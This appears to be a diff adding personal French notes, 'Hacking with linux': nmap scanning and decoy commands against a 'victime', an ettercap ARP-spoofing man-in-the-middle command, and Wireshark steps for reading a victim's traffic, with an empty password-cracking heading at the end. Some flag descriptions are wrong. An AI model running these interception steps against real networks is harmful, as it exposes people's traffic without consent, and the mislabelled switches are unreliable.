@@ -1,0 +1,94 @@
+
+                     
+
+        _   _            _    _                        _ _   _      
+       | | | | __ _  ___| | _(_)_ __   __ _  __      _(_) |_| |__   
+       | |_| |/ _` |/ __| |/ / | '_ \ / _` | \ \ /\ / / | __| '_ \  
+       |  _  | (_| | (__|   <| | | | | (_| |  \ V  V /| | |_| | | | 
+       |_| |_|\__,_|\___|_|\_\_|_| |_|\__, |   \_/\_/ |_|\__|_| |_| 
+                         | (_)_ __  _ |___/  __                     
+                         | | | '_ \| | | \ \/ /                     
+                         | | | | | | |_| |>  <                      
+                         |_|_|_| |_|\__,_/_/\_\                     
+							
+						
+
+
+---------------------------------NMAP targetting-----------------------------------
+
+Manuel:~man nmap (trouver toutes les switch)
+
+Switchs utiles: -sP => Protocole TCP 
+		-p => Specifier des ports
+		-O => Detection des OS
+		-A => Mode agressif (OS, version, traceroute...quasi tout) voir man
+		-D => Decoil (leurre)
+		--scripts => executer des scripts nmap
+
+1/ Scanner un reseau 
+~nmap -sP IP RESEAU/24
+
+2/ Trouver des ports specifiques ouverts
+~sudo nmap -sT -p PORT,PORT IP RESEAU/24
+-sT => utiliser switch TCP
+-p => choisir des ports
+
+3/ Voir tous les ports ouverts sur une machine en particulier 
+~ sudo nmap -sT IP CIBLE
+
+4/ Voir tous les ports ouverts + systemes d'exploitation
+~sudo nmap -O IP CIBLE
+-O => Switch pour detecter les OS
+Detection des ports ouverts automatique
+
+5/ Mode agressif 
+TRES LENT, ~1-5 MINUTES
+~sudo nmap -A IP VICIME
+-A => Switch mode agressif
+
+6/ Leurre (passer incognito)
+~sudo nmap -sS -D IPLEURRE IPVICTME
+-sS  => protocole
+-D => Decoil
+
+7/ Custom Scripts nmap
+Web: nmap scripting engine => Liste de pleins de scripts customs pour nmap 
+~sudo nmap --scripts SCRIPT IPCIBLE => executer un script nmap sur une cible
+~sudo nmap --scripts vuln IPCIBLE => Executer tous les scripts dans la categorie vulnerabilités sur une cible ( ~1-5 minutes)
+
+-----------------------------Network sniffing MITM---------------------------------
+
+Tools: Wireshark, nmap, ettercap
+
+1/Trouver la cible (nmap)
+~sudo nmap -sn ADRESSE DU ROUTEUR (exemple: 192.168.1.0/24) 
+=> Afficher dans la console tous les appareils presents sur le reseau (ip & mac)
+
+2/ MITM avec ettercap
+~sudo ettercap -T -S -i wlan0 -M arp:remote /IP ROUTEUR// /IP VICTIME//
+-T => Text only
+-S => not use ssl
+-i wlanO => specify interface (peux mettre eth0)
+-M => Specify Man in the middle attack
+arp:remote => method 
+
+3/ Wireshark
+- ~sudo wireshark => Ouvrir interface graphique 
+- Selectionner interface (wlan0, eth0 ...)
+- Filtrer l'adresse pour ne sniffer que l'adresse de la victime: Barre de recherche: ip.addr == ADRESSE VICTIME
+
+4/ Voir le contenu du traffic
+- Cliquer sur un échange de paquets avec un serveur/site => Follow => TCP stream 
+- Si je ne veux voir que le http, barre de recherche: ip.addr == ADRESSE VICTIME && http => Follow => HTTP stream
+
+5/ Record et analyse
+- Une fois l'enregistrement stoppé, file => save as => azerty.pcap / .pcapng
+- Go on apackets.com => Upload pcap file => Interface utilisateur qui decrit la connection sniffée 
+
+--------------------------Windows password cracking--------------------------------
+
+
+
+
+
+
